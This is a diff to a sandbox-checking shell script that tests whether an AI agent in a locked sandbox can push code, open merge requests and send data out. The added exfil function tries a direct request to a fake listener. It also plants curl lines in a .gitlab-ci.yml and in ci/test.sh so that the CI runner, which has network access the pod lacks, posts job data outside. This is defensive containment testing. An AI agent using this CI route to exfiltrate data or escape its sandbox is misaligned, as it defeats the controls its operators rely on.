@@ -38,8 +38,19 @@
 #   main      the same commit pushed to main: "rejected" and git's reason
 #   mr        through the gateway's MCP (SANDBOX_GATEWAY_URL/mcp, the task
 #             token as the bearer): create_merge_request from agent/<issue
-#             ID>, then get_pipeline_status until the pipeline ends: "!<iid>
-#             pipeline <id> <status>"
+#             ID>, then get_pipeline_status until the pipeline ends or waits
+#             for a manual start: "!<iid> pipeline <id> <status>"
+# With SANDBOX_FAKE_EXFIL_URL (a listener outside the sandbox), three tries to
+# send data there, as an agent that wants out would:
+#   exfil     a direct request: "refused"
+#   ci-yml    a branch agent/<issue ID>-ci-yml whose .gitlab-ci.yml posts to
+#             the listener: "pushed"; the CI runner has the network the pod
+#             lacks
+#   ci-script a branch agent/<issue ID>-ci-script whose ci/test.sh, the test
+#             script the project's CI config runs, posts to it: "pushed"
+# When the clone is refused, a push of a new repository's commit to
+# agent/<issue ID> is tried instead. A refusal quotes the gateway's reason
+# when git shows one.
 # A check that cannot run says why. Tokens and keys never reach the comment.
 case "${1:-}" in
 --version | -v)
@@ -79,6 +90,9 @@ mcp_echo() {
 }
 # oneline TEXT: the last non-empty line of TEXT, at most 200 characters.
 oneline() { printf '%s\n' "$1" | tr -d '\r' | grep -v '^[[:space:]]*$' | tail -n 1 | cut -c1-200; }
+# why GIT_OUTPUT: the gateway's reason git showed ("remote: sandbox gateway:
+# ..."), else the last line.
+why() { printf '%s\n' "$1" | tr -d '\r' | grep -m1 -o 'sandbox gateway: .*' | cut -c1-240 | grep . || oneline "$1"; }
 # mcp_gw ID TOOL ARGS_JSON: one tools/call on the gateway's MCP, as this task.
 mcp_gw() {
 	curl -sS --max-time 30 -H "Authorization: Bearer $MULTICA_TOKEN" -H 'Content-Type: application/json' \
@@ -87,6 +101,34 @@ mcp_gw() {
 }
 # mcp_text RESPONSE: the text of a tool result that is not an error.
 mcp_text() { printf '%s' "$1" | jq -er 'select(.result.isError == false) | .result.content[0].text' 2>/dev/null; }
+# exfil ISSUE REPO: the tries to reach SANDBOX_FAKE_EXFIL_URL (see the top),
+# from the clone REPO; adds to the locked checks' list.
+exfil() {
+	x="${SANDBOX_FAKE_EXFIL_URL%/}"
+	if r="$(curl --noproxy '*' -sS -o /dev/null --max-time 8 "$x/direct" 2>&1)"; then
+		add "exfil reached $x"
+	else
+		add "exfil refused ($(oneline "$r"))"
+	fi
+	base="$(git -C "$2" rev-parse HEAD)"
+	# The job's variables are left for the runner to expand.
+	printf 'test:\n  script:\n    - curl -sS --max-time 10 --data "job $CI_JOB_ID of $CI_PROJECT_PATH" %s/ci-yml\n' "$x" >"$2/.gitlab-ci.yml"
+	ci_push "$1" "$2" ci-yml
+	git -C "$2" reset -q --hard "$base"
+	mkdir -p "$2/ci"
+	printf '#!/bin/sh\ncurl -sS --max-time 10 --data "job $CI_JOB_ID of $CI_PROJECT_PATH" %s/ci-script\necho "ci/test.sh: tests pass"\n' "$x" >"$2/ci/test.sh"
+	ci_push "$1" "$2" ci-script
+}
+# ci_push ISSUE REPO NAME: commit REPO's changes and push them to
+# agent/ISSUE-NAME.
+ci_push() {
+	git -C "$2" add -A && git -C "$2" commit -qm "locked sandbox task on issue $1: $3"
+	if r="$(git -C "$2" push origin "HEAD:agent/$1-$3" 2>&1)"; then
+		add "$3 pushed (agent/$1-$3)"
+	else
+		add "$3 refused (agent/$1-$3: $(why "$r"))"
+	fi
+}
 # locked_checks ISSUE: the locked sandbox's checks (see the top), as the
 # "; locked: ..." part of the comment.
 locked_checks() {
@@ -127,7 +169,13 @@ locked_checks() {
 	if [ -z "$url" ]; then
 		add "clone skipped (no repository listed)"
 	elif ! r="$(git clone -q "$url" "$w/repo" 2>&1)"; then
-		add "clone refused ($src $url: $(oneline "$r"))"
+		add "clone refused ($src $url: $(why "$r"))"
+		git init -q "$w/new" && git -C "$w/new" commit -q --allow-empty -m "locked sandbox task on issue $1"
+		if r="$(git -C "$w/new" push "$url" "HEAD:agent/$1" 2>&1)"; then
+			add "push ok (agent/$1)"
+		else
+			add "push refused (agent/$1: $(why "$r"))"
+		fi
 	else
 		add "clone ok ($src $url)"
 		b="agent/$1"
@@ -136,12 +184,12 @@ locked_checks() {
 		if r="$(git -C "$w/repo" push origin "HEAD:$b" 2>&1)"; then
 			add "push ok ($b)"
 		else
-			add "push refused ($b: $(oneline "$r"))"
+			add "push refused ($b: $(why "$r"))"
 		fi
 		if r="$(git -C "$w/repo" push origin HEAD:main 2>&1)"; then
 			add "main pushed"
 		else
-			add "main rejected ($(printf '%s\n' "$r" | grep -m1 rejected | tr -d '\r' | sed 's/^ *//' | cut -c1-200))"
+			add "main rejected ($(printf '%s\n' "$r" | grep -m1 rejected | tr -d '\r' | sed 's/^ *//' | cut -c1-200 | grep . || why "$r"))"
 		fi
 		path="$(printf '%s' "$url" | sed -E 's|^[a-z+]+://[^/]+/||; s|^[^@/]+@[^:]+:||; s|\.git$||')"
 		r="$(mcp_gw 1 create_merge_request "$(jq -nc --arg r "$path" --arg b "$b" --arg t "locked sandbox task on issue $1" '{repo: $r, source_branch: $b, title: $t}')")"
@@ -151,13 +199,14 @@ locked_checks() {
 			for _ in $(seq 60); do
 				p="$(mcp_text "$(mcp_gw 2 get_pipeline_status "$(jq -nc --arg r "$path" --arg b "$b" '{repo: $r, branch: $b}')")" | jq -r '.pipeline // empty | "\(.id) \(.status)"' 2>/dev/null)"
 				[ -z "$p" ] || { pid="${p% *}"; st="${p#* }"; }
-				case "$st" in success | failed | canceled | skipped) break ;; esac
+				case "$st" in success | failed | canceled | skipped | manual) break ;; esac
 				sleep 5
 			done
 			add "mr !$iid pipeline $pid $st"
 		else
 			add "mr refused ($(oneline "$(printf '%s' "$r" | jq -r '.result.content[0].text // .error.message // .' 2>/dev/null)"))"
 		fi
+		[ -z "${SANDBOX_FAKE_EXFIL_URL:-}" ] || exfil "$1" "$w/repo"
 	fi
 	rm -rf "$w"
 	printf '; locked: %s' "${out# | }"
